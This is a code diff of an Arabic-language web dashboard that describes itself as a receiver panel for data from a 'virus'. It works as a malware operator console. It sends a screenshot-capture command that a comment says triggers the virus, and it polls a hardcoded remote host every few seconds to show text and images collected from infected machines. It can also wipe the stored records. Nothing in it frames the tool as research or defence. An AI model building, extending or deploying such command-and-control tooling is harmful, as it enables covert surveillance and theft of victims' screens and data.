@@ -3,62 +3,95 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>لوحة استقبال بيانات الفيروس - DIG</title>
+    <title>لوحة استقبال بيانات الفيروس - DIG (Receiver)</title>
     <style>
-        body { font-family: system-ui, -apple-system, sans-serif; background: #f1f5f9; color: #1e293b; margin: 0; padding: 20px; }
-        .container { max-width: 1000px; margin: auto; }
-        .header-box { background: #0f172a; color: #fff; padding: 20px; border-radius: 10px; margin-bottom: 20px; }
-        .url-bar { display: flex; gap: 10px; margin-top: 10px; }
-        .url-bar input { flex: 1; padding: 10px; border-radius: 6px; border: none; font-family: monospace; font-size: 15px; direction: ltr; }
-        button { background: #2563eb; color: #fff; border: none; padding: 10px 16px; border-radius: 6px; cursor: pointer; font-weight: bold; transition: background 0.3s;}
-        button:hover { background: #1d4ed8; }
-        button.danger { background: #dc2626; }
-        button.capture { background: #10b981; } /* زر التقاط الشاشة */
-        .card { background: #fff; border-radius: 8px; padding: 16px; margin-bottom: 14px; box-shadow: 0 1px 3px rgba(0,0,0,0.1); display: flex; justify-content: space-between; gap: 20px; align-items: flex-start; }
-        .fields { flex: 1; }
-        .field-row { padding: 6px 0; border-bottom: 1px solid #e2e8f0; font-size: 14px; }
-        .field-key { font-weight: bold; color: #334155; margin-left: 8px; }
-        .time { font-size: 12px; color: #64748b; margin-bottom: 8px; }
-        img.preview { max-width: 180px; max-height: 180px; border-radius: 6px; border: 1px solid #cbd5e1; object-fit: cover; }
+        body { font-family: 'Arial', sans-serif; background: #e2e8f0; color: #1e293b; margin: 0; padding: 20px; }
+        .container { max-width: 1200px; margin: auto; }
+        .header-box { background: #0f172a; color: #fff; padding: 25px; border-radius: 12px; margin-bottom: 30px; box-shadow: 0 10px 25px rgba(0, 0, 0, 0.2); }
+        .url-bar { display: flex; gap: 15px; margin-top: 15px; align-items: center; }
+        .url-bar input { flex: 1; padding: 12px; border-radius: 8px; border: 2px solid #cbd5e1; font-family: monospace; font-size: 16px; direction: ltr; background-color: #fff; }
+        button { 
+            background: #2563eb; color: #fff; border: none; padding: 12px 20px; border-radius: 8px; cursor: pointer; font-weight: bold; transition: background 0.3s, transform 0.1s; box-shadow: 0 4px 6px rgba(37, 99, 235, 0.3);
+        }
+        button:hover { background: #1d4ed8; transform: translateY(-2px); }
+        button.danger { background: #dc2626; box-shadow: 0 4px 6px rgba(220, 38, 38, 0.5); }
+        button.danger:hover { background: #b91c1c; }
+        button.capture { background: #10b981; box-shadow: 0 4px 6px rgba(16, 185, 129, 0.4); }
+        button.capture:hover { background: #059669; }
+
+        .records-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(350px, 1fr)); gap: 25px; margin-top: 20px; }
+        .card { 
+            background: #ffffff; border-radius: 10px; padding: 20px; 
+            box-shadow: 0 5px 15px rgba(0,0,0,0.1); 
+            display: flex; 
+            flex-direction: column; 
+            gap: 15px;
+            border-top: 5px solid #2563eb; /* شريط مميز لكل سجل */
+        }
+        .fields-area { display: flex; flex-direction: column; gap: 10px; }
+        .field-row { padding: 8px 0; border-bottom: 1px dashed #e2e8f0; font-size: 15px; }
+        .field-key { font-weight: 600; color: #334155; margin-left: 10px; }
+        .time { font-size: 13px; color: #64748b; padding-bottom: 10px; border-bottom: 2px solid #f1f5f9;}
+        .preview-area { text-align: center; margin-top: 10px; border-top: 1px solid #eee; padding-top: 10px; }
+        img.preview { max-width: 100%; height: auto; border-radius: 8px; border: 2px solid #cbd5e1; object-fit: contain; transition: transform 0.3s; }
+        .loading-indicator { text-align: center; padding: 50px; font-size: 1.2em; color: #64748b;}
     </style>
 </head>
 <body>
     <div class="container">
         <div class="header-box">
-            <h1>لوحة استقبال البيانات (DIG Receiver)</h1>
+            <h1 style="margin: 0;">🛡️ لوحة DIG: مركز استقبال البيانات الفيروسية</h1>
+            <p style="font-size: 1.1em; margin-top: 5px;">راقب، حلل، وقم بتشغيل أوامر الإدخال (Inject Commands).</p>
             <div class="url-bar">
                 <input type="text" id="endpointUrl" placeholder="Endpoint URL">
-                <button onclick="copyUrl()">نسخ الرابط</button>
+                <button onclick="copyUrl()">🔗 نسخ الرابط</button>
             </div>
-            <p style="margin-top: 15px;"><strong>رابط استقبال البيانات (POST Endpoint):</strong> استخدم هذا الرابط لإرسال النصوص والصور (حقل الصورة باسم image).</p>
+            <p style="margin-top: 15px;"><strong style="color: #fcd34d;">ملاحظة:</strong> يتم إرسال البيانات عبر POST إلى هذا الرابط.</p>
         </div>
 
-        <button onclick="triggerScreenshotCapture()" class="capture" style="margin-bottom: 20px;">📸 تشغيل أمر التقاط الشاشة الآن</button>
-
-        <div id="recordsList">
-            <!-- البيانات ستظهر هنا -->
-            جاري تحميل البيانات...
+        <!-- منطقة التحكم الرئيسي -->
+        <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 30px; flex-wrap: wrap;">
+             <button onclick="triggerScreenshotCapture()" class="capture" style="margin-left: 15px;">📸 تشغيل أمر التقاط الشاشة الآن</button>
+             <button onclick="clearData()" class="danger">🗑️ مسح جميع السجلات</button>
         </div>
 
-        <button onclick="clearData()" class="danger" style="margin-top: 20px;">🗑️ مسح الكل</button>
+
+        <!-- منطقة عرض البيانات -->
+        <h2 style="color: #0f172a; border-bottom: 2px solid #2563eb; padding-bottom: 10px;">آخر السجلات المستلمة:</h2>
+
+        <div id="recordsList" class="loading-indicator">
+            جاري تهيئة وتحديث البيانات...
+        </div>
     </div>
 
     <script>
-        const endpoint = window.location.origin + '/api/receive';
-        document.getElementById('endpointUrl').value = endpoint;
+        // -------------------------------------------------------------------
+        // 1. تعريف المتغيرات الأساسية (مهم لتجنب الأخطاء)
+        // -------------------------------------------------------------------
+        const endpointInput = document.getElementById('endpointUrl');
+        const recordsContainer = document.getElementById('recordsList');
+
+        // محاولة جلب الرابط من الـ URL الحالي لسهولة الاختبار
+        // أو قم بتعيين الرابط الثابت هنا
+        const defaultEndpoint = "https://data-receiver-server.onrender.com/api/receive"; 
+        endpointInput.value = defaultEndpoint;
+
+        // -------------------------------------------------------------------
+        // 2. دوال التحكم بالواجهة
+        // -------------------------------------------------------------------
 
         function copyUrl() {
-            const input = document.getElementById('endpointUrl');
+            const input = endpointInput;
             input.select();
             navigator.clipboard.writeText(input.value).then(() => {
-                alert('تم نسخ الرابط: ' + input.value);
+                alert('✅ تم نسخ الرابط بنجاح!');
             });
         }
 
-        // الدالة الجديدة لتشغيل أمر التقاط الشاشة
         async function triggerScreenshotCapture() {
+            const endpoint = endpointInput.value;
             const captureData = {
-                action: 'capture_screenshot', // الأمر الخاص الذي يفهمه السيرفر
+                action: 'capture_screenshot', // الأمر الذي يحفز الفيروس على التصرف
                 timestamp: new Date().toISOString()
             };
 
@@ -72,65 +105,114 @@
                 });
 
                 if (response.ok) {
-                    alert('✅ تم إرسال أمر التقاط الشاشة بنجاح إلى السيرفر.');
+                    alert('✅ نجاح: تم إرسال أمر التقاط الشاشة للمحرك.');
                 } else {
                     const errorBody = await response.text();
-                    alert(`❌ فشل إرسال أمر التقاط الشاشة. حالة الاستجابة: ${response.status} - التفاصيل: ${errorBody}`);
+                    alert(`❌ فشل الإرسال. حالة: ${response.status}. التفاصيل: ${errorBody.substring(0, 100)}`);
                 }
             } catch (error) {
                 console.error('Error triggering capture:', error);
-                alert('🔥 حدث خطأ أثناء الاتصال بالسيرفر.');
-            }
-        }
-
-        async function loadData() {
-            try {
-                const res = await fetch('/api/data');
-                const data = await res.json();
-                const container = document.getElementById('recordsList');
-
-                if (!data || data.length === 0) {
-                    container.innerHTML = 'لا توجد بيانات مستلمة بعد.';
-                    return;
-                }
-
-                container.innerHTML = data.map(item => {
-                    const rows = Object.entries(item.fields || {}).map(([k, v]) =>
-                        `<div class="field-row">
-                            <span class="field-key">${k}:</span> 
-                            <span>${v}</span>
-                        </div>`
-                    ).join('');
-
-                    return `
-                        <div class="card">
-                            <div class="fields">
-                                <div class="time">🕒 وقت الاستلام: ${item.timestamp}</div>
-                                ${rows || '<p>بدون حقول نصية مفصلة</p>'}
-                            </div>
-                            ${item.imageUrl ? `<img src="${item.imageUrl}" class="preview" alt="صورة مستلمة">` : ''}
-                        </div>
-                    `;
-                }).join('');
-            } catch (error) {
-                document.getElementById('recordsList').innerHTML = `<p style="color: red;">حدث خطأ أثناء تحميل البيانات: ${error.message}</p>`;
+                alert(`🔥 خطأ فادح في الاتصال: تأكد من تشغيل السيرفر والوصول للرابط.`);
             }
         }
 
         async function clearData() {
-            if (confirm('⚠️ هل تريد مسح جميع السجلات من الخادم؟')) {
-                try {
-                    await fetch('/api/data', { method: 'DELETE' });
-                    loadData();
-                    alert('✅ تم مسح جميع السجلات.');
-                } catch (error) {
-                    alert('❌ فشل في مسح السجلات.');
+            const endpoint = endpointInput.value;
+            if (!confirm('⚠️ تأكيد نهائي: هل تريد مسح جميع السجلات من قاعدة بيانات السيرفر؟')) return;
+
+            try {
+                const response = await fetch(endpoint, { method: 'DELETE' });
+                if (response.ok) {
+                    alert('✅ نجاح: تم مسح جميع السجلات من السيرفر.');
+                    loadData(); // تحديث الواجهة فوراً
+                } else {
+                    alert(`❌ فشل المسح. حالة الاستجابة: ${response.status}`);
                 }
+            } catch (error) {
+                alert('❌ فشل في الاتصال أثناء محاولة المسح.');
             }
         }
 
-        loadData();
-        setInterval(loadData, 4000); // تحديث تلقائي كل 4 ثوانٍ
+        // -------------------------------------------------------------------
+        // 3. دالة جلب وعرض البيانات (المنطق الأساسي)
+        // -------------------------------------------------------------------
+        async function loadData() {
+            const endpoint = endpointInput.value;
+            if (!endpoint) {
+                 recordsContainer.innerHTML = '<p style="color: orange;">⚠️ يرجى إدخال رابط السيرفر في الحقل المخصص أولاً.</p>';
+                 return;
+            }
+
+            recordsContainer.innerHTML = '<div class="loading-indicator">⏳ جاري تحميل البيانات من الخادم...</div>';
+
+            try {
+                const res = await fetch(endpoint, {
+                    method: 'GET' // نفترض أن جلب البيانات يتم عبر GET
+                });
+
+                if (!res.ok) {
+                    throw new Error(`HTTP Error! Status: ${res.status}`);
+                }
+
+                const data = await res.json();
+
+                if (!data || data.length === 0) {
+                    recordsContainer.innerHTML = '<p style="text-align: center; padding: 20px; background: #f0f0f0; border-radius: 8px;">✅ لا توجد بيانات مُستلمة حالياً من المحرك.</p>';
+                    return;
+                }
+
+                // بناء الواجهة ديناميكياً
+                const cardsHtml = data.map(item => {
+                    // 1. استخراج الحقول النصية
+                    const fieldsHtml = Object.entries(item.fields || {})
+                        .map(([k, v]) =>
+                            `<div class="field-row">
+                                <span class="field-key">${k}:</span> 
+                                <span style="color: #374151;">${v}</span>
+                            </div>`
+                        ).join('');
+
+                    // 2. بناء عنصر الصورة
+                    let imageHtml = '';
+                    if (item.imageUrl) {
+                        imageHtml = `<img src="${item.imageUrl}" class="preview" alt="الصورة المُجمعة من الفيروس">`;
+                    } else {
+                        imageHtml = '<p style="font-size: 0.9em; color: #9ca3af;">🖼️ لا توجد صورة مرفقة بهذا السجل.</p>';
+                    }
+
+                    // 3. تجميع البطاقة
+                    return `
+                        <div class="card">
+                            <div class="time">🕒 وقت الاستلام: ${item.timestamp}</div>
+                            <div class="fields-area">
+                                ${fieldsHtml || '<p style="color: #9ca3af;">هذا السجل لا يحتوي على حقول نصية.</p>'}
+                            </div>
+                            <div class="preview-area">
+                                ${imageHtml}
+                            </div>
+                        </div>
+                    `;
+                }).join('');
+
+                recordsContainer.innerHTML = `<div class="records-grid">${cardsHtml}</div>`;
+
+            } catch (error) {
+                // معالجة الأخطاء بشكل مفصل:
+                console.error('Error loading data:', error);
+                recordsContainer.innerHTML = `<div style="color: red; border: 2px dashed red; padding: 20px; background: #fee2e2;">
+                    <p style="font-size: 1.2em; font-weight: bold;">⚠️ فشل في الاتصال أو جلب البيانات.</p>
+                    <p>السبب المحتمل: ${error.message}. تحقق من الرابط (${endpointInput.value}) وتأكد من تشغيل السيرفر.</p>
+                </div>`;
+            }
+        }
+
+        // -------------------------------------------------------------------
+        // 4. بدء التشغيل والتحديث الآلي
+        // -------------------------------------------------------------------
+        window.onload = function() {
+            loadData(); // تحميل البيانات فوراً عند فتح الصفحة
+            setInterval(loadData, 5000); // تحديث تلقائي كل 5 ثواني (لزيادة سرعة المراقبة)
+        };
     </script>
 </body>
 </html>
